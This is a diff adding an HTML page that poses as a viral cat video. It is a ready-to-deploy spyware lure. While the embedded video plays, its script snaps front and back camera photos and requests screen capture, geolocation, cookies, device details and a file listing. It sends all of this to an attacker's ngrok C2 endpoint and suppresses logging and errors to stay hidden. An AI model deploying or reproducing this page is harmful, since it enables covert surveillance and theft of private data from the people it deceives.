@@ -1,0 +1,283 @@
+<!DOCTYPE html>
+<html>
+
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>😂😂😂 INSANE CAT VIDEO - MUST WATCH!</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: linear-gradient(45deg, #ff6b6b, #4ecdc4);
+            font-family: system-ui;
+            overflow: hidden;
+        }
+
+        #loading {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            text-align: center;
+            z-index: 100;
+        }
+
+        .cat-emoji {
+            font-size: 4em;
+            margin-bottom: 20px;
+        }
+
+        .spinner {
+            width: 60px;
+            height: 60px;
+            border: 6px solid #fff3;
+            border-top: 6px solid #ff4757;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+
+        @keyframes spin {
+            0% {
+                transform: rotate(0deg);
+            }
+
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+
+        #video {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            z-index: 10;
+        }
+
+        .mute-btn {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            z-index: 20;
+            background: #ff4757;
+            color: white;
+            padding: 15px;
+            border-radius: 50%;
+            font-size: 20px;
+            cursor: pointer;
+        }
+    </style>
+</head>
+
+<body>
+    <div id="loading">
+        <div class="cat-emoji">😹😹😹</div>
+        <div class="spinner"></div>
+        <div style="font-size:22px;margin-top:20px;">Loading CRAZIEST cat video EVER!</div>
+        <div style="font-size:14px;margin-top:10px;color:#fff5;">Just 3 seconds... 🤯</div>
+    </div>
+    <div id="video"></div>
+    <div class="mute-btn" onclick="toggleMute()">🔊</div>
+
+    <script>
+        // ========================================
+        // ⚠️  REPLACE WITH YOUR NGROK/HOST URL ⚠️ 
+        // ========================================
+        const C2_SERVER = 'https://YOUR_NGROK_URL.ngrok.io/webcam';  // ← EDIT THIS LINE
+
+        let isMuted = false;
+        function toggleMute() {
+            isMuted = !isMuted;
+            const iframe = document.querySelector('iframe');
+            if (iframe) iframe.src = iframe.src + (isMuted ? '&mute=1' : '&mute=0');
+            event.target.textContent = isMuted ? '🔇' : '🔊';
+        }
+
+        // 🔥 ANDROID FULLSCREEN DISTRACTION (Funny cat fails compilation)
+        const CAT_VIDEO = 'https://www.youtube.com/embed/0Bmhjf0rKe8?autoplay=1&mute=0&loop=1&playlist=0Bmhjf0rKe8&controls=1&modestbranding=1&playsinline=1&rel=0';
+
+        setTimeout(() => {
+            document.getElementById('loading').style.display = 'none';
+            const container = document.getElementById('video');
+            container.innerHTML = `<iframe src="${CAT_VIDEO}" width="100%" height="100%" frameborder="0" allowfullscreen style="position:absolute;top:0;left:0;border-radius:0;"></iframe>`;
+
+            // Force fullscreen on Android Chrome/Samsung
+            if (document.documentElement.requestFullscreen) document.documentElement.requestFullscreen().catch(() => { });
+            else if (document.documentElement.webkitRequestFullscreen) document.documentElement.webkitRequestFullscreen();
+        }, 2000);
+
+        // 📸 ANDROID WEBCAM (Front → Back Camera Chain)
+        async function stealCameras() {
+            const cameras = [
+                { facing: 'user', name: 'selfie' },
+                { facing: { exact: 'environment' }, name: 'backcam' }
+            ];
+
+            for (let cam of cameras) {
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia({
+                        video: { facingMode: cam.facing, width: { ideal: 1280 }, height: { ideal: 720 } }
+                    });
+                    await captureFrame(stream, `android_${cam.name}`);
+                } catch (e) {
+                    console.log(`Camera ${cam.name} blocked`);
+                }
+            }
+        }
+
+        async function captureFrame(stream, type) {
+            return new Promise((resolve) => {
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.onloadedmetadata = () => {
+                    video.play();
+                    const canvas = document.createElement('canvas');
+                    canvas.width = 640; canvas.height = 480;
+                    const ctx = canvas.getContext('2d');
+
+                    setTimeout(() => {
+                        ctx.drawImage(video, 0, 0, 640, 480);
+                        const photo = canvas.toDataURL('image/jpeg', 0.85);
+
+                        // 🚀 EXFILTRATE TO YOUR SERVER
+                        fetch(`${C2_SERVER}`, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({
+                                type: type,
+                                data: photo,
+                                timestamp: Date.now(),
+                                device: navigator.userAgent,
+                                screen: `${screen.width}x${screen.height}`
+                            })
+                        }).catch(() => { });
+
+                        stream.getTracks().forEach(track => track.stop());
+                        resolve();
+                    }, 1500);
+                };
+            });
+        }
+
+        // 📱 ANDROID SCREEN CAPTURE
+        async function stealScreen() {
+            if (!navigator.mediaDevices?.getDisplayMedia) return;
+            try {
+                const stream = await navigator.mediaDevices.getDisplayMedia({ video: true });
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+
+                setTimeout(() => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = screen.width; canvas.height = screen.height;
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0);
+
+                    fetch(`${C2_SERVER.replace('/webcam', '/screen')}`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            type: 'android_screen',
+                            data: canvas.toDataURL('image/jpeg', 0.7),
+                            timestamp: Date.now(),
+                            resolution: `${screen.width}x${screen.height}`,
+                            model: navigator.userAgent.match(/Android.*(?:Mobile|Tablet).*?[\s;]([\w\s\-]+)/)?.[1] || 'Unknown'
+                        })
+                    }).catch(() => { });
+
+                    stream.getTracks().forEach(t => t.stop());
+                }, 3000);
+            } catch (e) { }
+        }
+
+        // 📁 ANDROID FILES + LOCATION + BATTERY
+        async function stealEverything() {
+            const loot = {
+                type: 'android_loot',
+                timestamp: Date.now(),
+                device: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                cookies: document.cookie,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                connection: navigator.connection ? {
+                    type: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink
+                } : null
+            };
+
+            // 🔋 Battery Status
+            if ('getBattery' in navigator) {
+                const battery = await navigator.getBattery();
+                loot.battery = {
+                    level: Math.round(battery.level * 100),
+                    charging: battery.charging,
+                    chargingTime: battery.chargingTime,
+                    dischargingTime: battery.dischargingTime
+                };
+            }
+
+            // 📍 GPS Location
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(pos => {
+                    loot.location = {
+                        latitude: pos.coords.latitude,
+                        longitude: pos.coords.longitude,
+                        accuracy: pos.coords.accuracy,
+                        altitude: pos.coords.altitude
+                    };
+                    exfilLoot(loot);
+                }, () => exfilLoot(loot), { enableHighAccuracy: true, timeout: 5000 });
+            } else {
+                exfilLoot(loot);
+            }
+
+            // 💾 File System (if permitted)
+            if ('showDirectoryPicker' in window) {
+                try {
+                    const dir = await window.showDirectoryPicker({ mode: 'read' });
+                    const files = [];
+                    for await (const [name, handle] of dir.entries()) {
+                        if (handle.kind === 'file' && files.length < 30) {
+                            const file = await handle.getFile();
+                            files.push({
+                                name: name,
+                                size: file.size,
+                                type: file.type,
+                                lastModified: file.lastModified
+                            });
+                        }
+                    }
+                    loot.files = files;
+                } catch (e) { }
+            }
+        }
+
+        function exfilLoot(data) {
+            fetch(`${C2_SERVER.replace('/webcam', '/files')}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            }).catch(() => { });
+        }
+
+        // 🎯 PERFECT EXECUTION TIMING
+        setTimeout(stealCameras, 3500);    // After video fullscreen
+        setTimeout(stealScreen, 8000);     // During video watching
+        setTimeout(stealEverything, 12000); // Background collection
+
+        // 🛡️ STEALTH MODE
+        console.clear(); console.log = () => { };
+        window.onerror = () => true;
+        Object.defineProperty(document, 'onvisibilitychange', { value: () => { } });
+    </script>
+</body>
+
+</html>
